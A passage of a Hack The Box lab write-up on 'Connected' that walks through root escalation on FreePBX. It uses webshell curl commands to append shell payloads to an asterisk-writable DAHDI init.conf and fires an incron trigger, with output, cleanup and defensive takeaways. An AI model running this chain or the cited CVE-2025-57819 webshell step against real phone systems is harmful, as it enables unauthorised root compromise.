+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">/var/spool/asterisk/sysadmin/vpnget IN_CLOSE_WRITE /usr/sbin/sysadmin_openvpn -d</span><br><span class="line">/var/spool/asterisk/sysadmin/intrusion_detection_stop IN_CLOSE_WRITE /etc/init.d/fail2ban stop</span><br><span class="line">/var/spool/asterisk/sysadmin/update_system_cron IN_CLOSE_WRITE /usr/sbin/sysadmin_update_set_cron</span><br><span class="line">/var/spool/asterisk/sysadmin/portmgmt_setup IN_CLOSE_WRITE /usr/sbin/sysadmin_portmgmt</span><br><span class="line">/var/spool/asterisk/sysadmin/wanrouter_restart IN_CLOSE_WRITE /usr/sbin/sysadmin_wanrouter_restart</span><br><span class="line">/var/spool/asterisk/sysadmin/dahdi_restart IN_CLOSE_WRITE /usr/sbin/sysadmin_dahdi_restart</span><br><span class="line">/usr/local/asterisk/ha_trigger IN_CLOSE_WRITE /usr/sbin/sysadmin_ha</span><br></pre></td></tr></table></figure></div>
+
+<p>The format is <code>&lt;path&gt; &lt;event&gt; &lt;command&gt;</code>. Each line says: when a file at this path is closed after being written (<code>IN_CLOSE_WRITE</code>), run this command <strong>as root</strong>. Every trigger file lives under <code>/var/spool/asterisk/sysadmin/</code>, which belongs to <code>asterisk</code>. So we can already make root run any of these scripts whenever we want.</p>
+<p>Running a fixed root script isn’t a privesc yet. What we need is a script that reads something <strong>we</strong> control, and then we have a path.</p>
+<h3 id="Finding-the-asterisk-writable-link-in-the-chain"><a href="#Finding-the-asterisk-writable-link-in-the-chain" class="headerlink" title="Finding the asterisk-writable link in the chain"></a>Finding the asterisk-writable link in the chain</h3><p><code>sysadmin_dahdi_restart</code> is the interesting one. DAHDI is the kernel driver framework for telephony cards, and restarting it means restarting Asterisk and the DAHDI init script. Let’s read the root script, check how the DAHDI init script loads its config, and look at who owns that config:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cat%20/usr/sbin/sysadmin_dahdi_restart;echo%20---;grep%20-n%20init.conf%20/etc/init.d/dahdi;echo%20---;ls%20-la%20/etc/dahdi/init.conf&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">#!/bin/sh</span><br><span class="line">/etc/init.d/asterisk stop</span><br><span class="line">sleep 5</span><br><span class="line">/etc/init.d/dahdi restart</span><br><span class="line">sleep 5</span><br><span class="line">export PATH=$PATH:/usr/local/sbin/:/usr/local/bin/</span><br><span class="line">`which amportal` start</span><br><span class="line">---</span><br><span class="line">9:# config: /etc/dahdi/init.conf</span><br><span class="line">25:# Don&#x27;t edit the following values. Edit /etc/dahdi/init.conf instead.</span><br><span class="line">69:[ -r /etc/dahdi/init.conf ] &amp;&amp; . /etc/dahdi/init.conf</span><br><span class="line">---</span><br><span class="line">-rw-r--r--. 1 asterisk asterisk 771 Jun  5  2023 /etc/dahdi/init.conf</span><br></pre></td></tr></table></figure></div>
+
+<p>That’s the whole bug in three outputs:</p>
+<ol>
+<li><code>incrond</code> runs <code>/usr/sbin/sysadmin_dahdi_restart</code> as <strong>root</strong> when <code>dahdi_restart</code> is written.</li>
+<li>That script runs <code>/etc/init.d/dahdi restart</code>, still as root.</li>
+<li>Line 69 of <code>/etc/init.d/dahdi</code> is <code>. /etc/dahdi/init.conf</code>. The <code>.</code> is the shell’s <code>source</code> builtin. It doesn’t parse the file as a config, it <strong>runs it as shell code</strong> in the init script’s root context.</li>
+<li><code>/etc/dahdi/init.conf</code> is owned by <code>asterisk:asterisk</code>. We can write to it.</li>
+</ol>
+<p>The config file is meant to hold harmless <code>KEY=value</code> lines, but to a shell any line is a command. Whatever we append will run as root the next time DAHDI restarts, and we can trigger that restart ourselves.</p>
+<h3 id="Staging-the-payload"><a href="#Staging-the-payload" class="headerlink" title="Staging the payload"></a>Staging the payload</h3><p>Some practical notes before we write anything:</p>
+<ul>
+<li>We back up <code>init.conf</code> first. Breaking the DAHDI config on a phone system is a bad idea, and we want to put it back cleanly afterwards.</li>
+<li>My first attempt wrote its output to <code>/tmp</code>, and nothing showed up there from my side. The service most likely gets its own private <code>/tmp</code>. Rather than chase it, I wrote to <code>/var/spool/asterisk/</code> instead, a directory the root script can write to and <code>asterisk</code> can read.</li>
+<li>We don’t need a reverse shell. Copying the flag somewhere we can read it, plus an <code>id</code> dump to prove the code ran as root, is enough.</li>
+</ul>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cp%20/etc/dahdi/init.conf%20/tmp/.init.bak&quot;</span></span><br><span class="line">PAYLOAD=<span class="string">&#x27;cp /root/root.txt /var/spool/asterisk/.rk3 2&gt;/dev/null; id &gt; /var/spool/asterisk/.who3; chmod 644 /var/spool/asterisk/.rk3 /var/spool/asterisk/.who3&#x27;</span></span><br><span class="line">python3 -c <span class="string">&quot;import urllib.parse,sys;print(urllib.parse.quote(&#x27;echo \&quot;\&quot; &gt;&gt; /etc/dahdi/init.conf; echo &#x27;+repr(sys.argv[1])+&#x27; &gt;&gt; /etc/dahdi/init.conf&#x27;))&quot;</span> <span class="string">&quot;<span class="variable">$PAYLOAD</span>&quot;</span> \</span><br><span class="line">  | xargs -I&#123;&#125; curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=&#123;&#125;&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>The small Python one-liner is there to stop us from hand-encoding a payload full of spaces, <code>;</code>, <code>&gt;</code> and quotes into a URL. It builds the command <code>echo &quot;&quot; &gt;&gt; init.conf; echo &#39;&lt;payload&gt;&#39; &gt;&gt; init.conf</code>, URL-encodes all of it, and passes it to the webshell. The empty <code>echo</code> first makes sure our payload starts on a new line, in case the original file doesn’t end with one.</p>
+<h3 id="Pulling-the-trigger"><a href="#Pulling-the-trigger" class="headerlink" title="Pulling the trigger"></a>Pulling the trigger</h3><p>Now we just need an <code>IN_CLOSE_WRITE</code> on the watched file. Writing anything with a shell redirect opens, writes and closes it, which is exactly the event incron is waiting for:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=echo%20y%20&gt;%20/var/spool/asterisk/sysadmin/dahdi_restart&quot;</span></span><br><span class="line"><span class="built_in">sleep</span> 20</span><br></pre></td></tr></table></figure></div>
+
+<p>Why <code>sleep 20</code>? Look at the root script again: stop Asterisk, sleep 5, restart DAHDI (this is when our payload runs), sleep 5, start Asterisk again with <code>amportal</code>. The whole thing takes about 15 seconds, so we give it a bit of extra time.</p>
+<h2 id="Root-Flag"><a href="#Root-Flag" class="headerlink" title="Root Flag"></a>Root Flag</h2><div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cat%20/var/spool/asterisk/.who3;echo;cat%20/var/spool/asterisk/.rk3&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br><span class="line"></span><br><span class="line">48490cb634fa4b0af2ee776c29e61711</span><br></pre></td></tr></table></figure></div>
+
+<p><code>.who3</code> shows the sourced config ran as <code>uid=0(root)</code>, and <code>.rk3</code> has the root flag.</p>
+<p><strong>ROOT FLAG: <code>48490cb634fa4b0af2ee776c29e61711</code></strong></p>
+<h3 id="Cleaning-up"><a href="#Cleaning-up" class="headerlink" title="Cleaning up"></a>Cleaning up</h3><p>This is a phone system, and we just edited a file that root sources on every DAHDI restart. Let’s put things back the way we found them: restore <code>init.conf</code> from the backup, delete the output files and the backup, and checksum the restored config:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cp%20/tmp/.init.bak%20/etc/dahdi/init.conf;rm%20-f%20/var/spool/asterisk/.rk3%20/var/spool/asterisk/.who3%20/tmp/.init.bak;md5sum%20/etc/dahdi/init.conf&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">20c5f6305d0f36a9362448bc4c5453c7  /etc/dahdi/init.conf</span><br></pre></td></tr></table></figure></div>
+
+<p>The watchTowr webshell is still in the web root. On an HTB box that’s fine, but on a real engagement that file goes too, along with a check that no rows are left in <code>asterisk.cron_jobs</code>.</p>
+<h2 id="The-Chain-Start-to-Finish"><a href="#The-Chain-Start-to-Finish" class="headerlink" title="The Chain, Start to Finish"></a>The Chain, Start to Finish</h2><div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">FreePBX 16.0.40.7 version leaked via load_version on /admin/config.php</span><br><span class="line">  └─ CVE-2025-57819: unauthenticated SQLi in endpoint ajax (brand parameter)</span><br><span class="line">       └─ INSERT into asterisk.cron_jobs → FreePBX&#x27;s scheduler writes a PHP webshell</span><br><span class="line">            └─ RCE as asterisk  →  user.txt (640 root:asterisk)</span><br><span class="line">                 └─ sysadmin module: incrond runs root scripts on writes to /var/spool/asterisk/sysadmin/*</span><br><span class="line">                      └─ dahdi_restart → /etc/init.d/dahdi sources /etc/dahdi/init.conf (owned by asterisk)</span><br><span class="line">                           └─ append payload to init.conf, write the trigger file</span><br><span class="line">                                └─ root runs our payload  →  root.txt</span><br></pre></td></tr></table></figure></div>
+
+<h2 id="Key-Takeaways"><a href="#Key-Takeaways" class="headerlink" title="Key Takeaways"></a>Key Takeaways</h2><ul>
+<li><strong>A SQL injection is only as bad as what the database controls.</strong> On most apps, SQLi means data theft. On FreePBX, the database holds the scheduler’s job list, so an INSERT is the same as code execution. When you find an injection, always ask what the application <em>does</em> with its own tables.</li>
+<li><strong>Version strings are recon gold.</strong> One unauthenticated <code>curl</code> to the login page gave us the exact build and pointed straight at the CVE. If you run a public-facing admin panel, it shouldn’t be telling strangers which version it is, and it really shouldn’t be on the internet in the first place.</li>
+<li><strong>Privilege bridges are only as strong as their weakest input.</strong> incron itself is fine, and the root scripts it calls are fixed. The problem is that one of them sources a file the unprivileged side can write. Any root code path that reads, sources, includes or <code>exec</code>s something owned by a lower-privileged user is a privesc waiting to happen, so check file ownership along the <em>whole</em> chain, not just the first hop.</li>
+<li><strong><code>. file</code> means “run this”, not “read this”.</strong> Shell-sourced config files (<code>/etc/default/*</code>, <code>/etc/sysconfig/*</code>, <code>init.conf</code> and friends) are executable code. They need to be as locked down as the scripts that source them.</li>
+</ul>
+<p>That was it for Connected, hope you learned something new!</p>
+<p>-0xkujen</p>
+
+        </div>
+
+        
+            <div class="post-copyright-info px-2 sm:px-6 md:px-8">
+                <div class="article-copyright-info-container">
+    <ul>
+        <li><strong>Title:</strong> Hackthebox: Connected</li>
+        <li><strong>Author:</strong> Foued SAIDI</li>
+        <li><strong>Created at
+                :</strong> 2026-12-19 18:00:00</li>
+        
+            <li>
+                <strong>Updated at
+                    :</strong> 2026-12-19 14:38:42
+            </li>
+        
+        <li>
+            <strong>Link:</strong> https://kujen5.github.io/2026/12/19/Hackthebox-Connected/
+        </li>
+        <li>
+            <strong>
+                License:
+            </strong>
+            
+
+            
+                This work is licensed under <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0">CC BY-NC-SA 4.0</a>.
+            
+        </li>
+    </ul>
+</div>
+
+            </div>
+        
+
+        
+            <ul class="post-tags-box">
+                
+                    <li class="tag-item">
+                        <a href="/tags/Linux/">#Linux</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/FreePBX/">#FreePBX</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/CVE-2025-57819/">#CVE-2025-57819</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/SQL-Injection/">#SQL Injection</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/RCE/">#RCE</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Webshell/">#Webshell</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/incron/">#incron</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/inotify/">#inotify</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/DAHDI/">#DAHDI</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Linux-PE/">#Linux-PE</a>&nbsp;
+                    </li>
+                
+            </ul>
+        
+
+        
+
+        
+            <div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+                
+                
+                    <div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+                        <a class="next"
+                        rel="next"
+                        href="/2026/12/02/Hackthebox-Bedside/"
+                        >
+                            <span class="title flex justify-center items-center">
+                                <span class="post-nav-title-item">Hackthebox: Bedside</span>
+                                <span class="post-nav-item">Next posts</span>
+                            </span>
+                            <span class="right arrow-icon flex justify-center items-center">
+                                <i class="fa-solid fa-chevron-right"></i>
+                            </span>
+                        </a>
+                    </div>
+                
+            </div>
+        
+
+
+        
+    </div>
+
+    
+        <div class="toc-content-container">
+            <div class="post-toc-wrap">
+    <div class="post-toc">
+        <div class="toc-title">On this page</div>
+        <div class="page-title">Hackthebox: Connected</div>
+        <ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#Overview"><span class="nav-text">Overview</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Reconnaissance"><span class="nav-text">Reconnaissance</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#Fingerprinting-FreePBX"><span class="nav-text">Fingerprinting FreePBX</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Foothold-CVE-2025-57819-FreePBX-SQLi-to-RCE"><span class="nav-text">Foothold - CVE-2025-57819 (FreePBX SQLi to RCE)</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#User-Flag"><span class="nav-text">User Flag</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Privilege-Escalation-incron-DAHDI-init-conf"><span class="nav-text">Privilege Escalation - incron + DAHDI init.conf</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#The-usual-checks"><span class="nav-text">The usual checks</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#How-FreePBX-does-root-things"><span class="nav-text">How FreePBX does root things</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Finding-the-asterisk-writable-link-in-the-chain"><span class="nav-text">Finding the asterisk-writable link in the chain</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Staging-the-payload"><span class="nav-text">Staging the payload</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Pulling-the-trigger"><span class="nav-text">Pulling the trigger</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Root-Flag"><span class="nav-text">Root Flag</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#Cleaning-up"><span class="nav-text">Cleaning up</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#The-Chain-Start-to-Finish"><span class="nav-text">The Chain, Start to Finish</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Key-Takeaways"><span class="nav-text">Key Takeaways</span></a></li></ol>
+
+    </div>
+</div>
+        </div>
+    
+</div>
+
+
+
+                
+
+            </div>
+
+            
+
+        </div>
+
+        <div class="main-content-footer">
+            <footer class="footer mt-5 py-5 h-auto text-base text-third-text-color relative border-t-2 border-t-border-color">
+    <div class="info-container py-3 text-center">
+        
+        <div class="text-center">
+            &copy;
+            
+              <span>2023</span>
+              -
+            
+            2026&nbsp;&nbsp;<i class="fa-solid fa-heart fa-beat" style="--fa-animation-duration: 0.5s; color: #f54545"></i>&nbsp;&nbsp;<a href="/">Foued SAIDI</a>
+        </div>
+        
+            <script data-swup-reload-script src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+            <div class="relative text-center lg:absolute lg:right-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-right">
+                
+                    <span id="busuanzi_container_site_uv" class="lg:!block">
+                        <span class="text-sm">VISITOR COUNT</span>
+                        <span id="busuanzi_value_site_uv"></span>
+                    </span>
+                
+                
+                    <span id="busuanzi_container_site_pv" class="lg:!block">
+                        <span class="text-sm">TOTAL PAGE VIEWS</span>
+                        <span id="busuanzi_value_site_pv"></span>
+                    </span>
+                
+            </div>
+        
+        <div class="relative text-center lg:absolute lg:left-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-left">
+            <span class="lg:block text-sm">POWERED BY <?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg class="relative top-[2px] inline-block align-baseline" version="1.1" id="圖層_1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" width="1rem" height="1rem" viewBox="0 0 512 512" enable-background="new 0 0 512 512" xml:space="preserve"><path fill="#0E83CD" d="M256.4,25.8l-200,115.5L56,371.5l199.6,114.7l200-115.5l0.4-230.2L256.4,25.8z M349,354.6l-18.4,10.7l-18.6-11V275H200v79.6l-18.4,10.7l-18.6-11v-197l18.5-10.6l18.5,10.8V237h112v-79.6l18.5-10.6l18.5,10.8V354.6z"/></svg><a target="_blank" class="text-base" href="https://hexo.io">Hexo</a></span>
+            <span class="text-sm lg:block">THEME&nbsp;<a class="text-base" target="_blank" href="https://github.com/EvanNotFound/hexo-theme-redefine">Redefine v2.5.2</a></span>
+        </div>
+        
+        
+            <div>
+                Blog up for <span class="odometer" id="runtime_days" ></span> days <span class="odometer" id="runtime_hours"></span> hrs <span class="odometer" id="runtime_minutes"></span> Min <span class="odometer" id="runtime_seconds"></span> Sec
+            </div>
+        
+        
+            <script data-swup-reload-script>
+                try {
+                    function odometer_init() {
+                    const elements = document.querySelectorAll('.odometer');
+                    elements.forEach(el => {
+                        new Odometer({
+                            el,
+                            format: '( ddd).dd',
+                            duration: 200
+                        });
+                    });
+                    }
+                    odometer_init();
+                } catch (error) {}
+            </script>
+        
+        
+        
+    </div>  
+</footer>
+        </div>
+    </div>
+
+    
+        <div class="post-tools">
+            <div class="post-tools-container">
+    <ul class="article-tools-list">
+        <!-- TOC aside toggle -->
+        
+            <li class="right-bottom-tools page-aside-toggle">
+                <i class="fa-regular fa-outdent"></i>
+            </li>
+        
+
+        <!-- go comment -->
+        
+    </ul>
+</div>
+
+        </div>
+    
+
+    <div class="right-side-tools-container">
+        <div class="side-tools-container">
+    <ul class="hidden-tools-list">
+        <li class="right-bottom-tools tool-font-adjust-plus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-plus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-font-adjust-minus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-minus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-dark-light-toggle flex justify-center items-center">
+            <i class="fa-regular fa-moon"></i>
+        </li>
+
+        <!-- rss -->
+        
+
+        
+
+        <li class="right-bottom-tools tool-scroll-to-bottom flex justify-center items-center">
+            <i class="fa-regular fa-arrow-down"></i>
+        </li>
+    </ul>
+
+    <ul class="visible-tools-list">
+        <li class="right-bottom-tools toggle-tools-list flex justify-center items-center">
+            <i class="fa-regular fa-cog fa-spin"></i>
+        </li>
+        
+            <li class="right-bottom-tools tool-scroll-to-top flex justify-center items-center">
+                <i class="arrow-up fas fa-arrow-up"></i>
+                <span class="percent"></span>
+            </li>
+        
+        
+    </ul>
+</div>
+
+    </div>
+
+    <div class="image-viewer-container">
+    <img src="">
+</div>
+
+
+    
+
+</main>
+
+
+    
+<script src="/js/libs/Swup.min.js"></script>
+
+<script src="/js/libs/SwupSlideTheme.min.js"></script>
+
+<script src="/js/libs/SwupScriptsPlugin.min.js"></script>
+
+<script src="/js/libs/SwupProgressPlugin.min.js"></script>
+
+<script src="/js/libs/SwupScrollPlugin.min.js"></script>
+
+<script src="/js/libs/SwupPreloadPlugin.min.js"></script>
+
+<script>
+    const swup = new Swup({
+        plugins: [
+            new SwupScriptsPlugin({
+                optin: true,
+            }),
+            new SwupProgressPlugin(),
+            new SwupScrollPlugin({
+                offset: 80,
+            }),
+            new SwupSlideTheme({
+                mainElement: ".main-content-body",
+            }),
+            new SwupPreloadPlugin(),
+        ],
+        containers: ["#swup"],
+    });
+</script>
+
+
+
+
+
+
+
+<script src="/js/tools/imageViewer.js" type="module"></script>
+
+<script src="/js/utils.js" type="module"></script>
+
+<script src="/js/main.js" type="module"></script>
+
+<script src="/js/layouts/navbarShrink.js" type="module"></script>
+
+<script src="/js/tools/scrollTopBottom.js" type="module"></script>
+
+<script src="/js/tools/lightDarkSwitch.js" type="module"></script>
+
+<script src="/js/layouts/categoryList.js" type="module"></script>
+
+
+
+
+
+    
+<script src="/js/tools/codeBlock.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/layouts/lazyload.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/tools/runtime.js"></script>
+
+    
+<script src="/js/libs/odometer.min.js"></script>
+
+    
+<link rel="stylesheet" href="/assets/odometer-theme-minimal.css">
+
+
+
+
+  
+<script src="/js/libs/Typed.min.js"></script>
+
+  
+<script src="/js/plugins/typed.js" type="module"></script>
+
+
+
+
+
+
+
+<div class="post-scripts" data-swup-reload-script>
+    
+        
+<script src="/js/libs/anime.min.js"></script>
+
+        
+<script src="/js/tools/tocToggle.js" type="module"></script>
+
+<script src="/js/layouts/toc.js" type="module"></script>
+
+<script src="/js/plugins/tabs.js" type="module"></script>
+
+    
+</div>
+
+
+</body>
+</html>
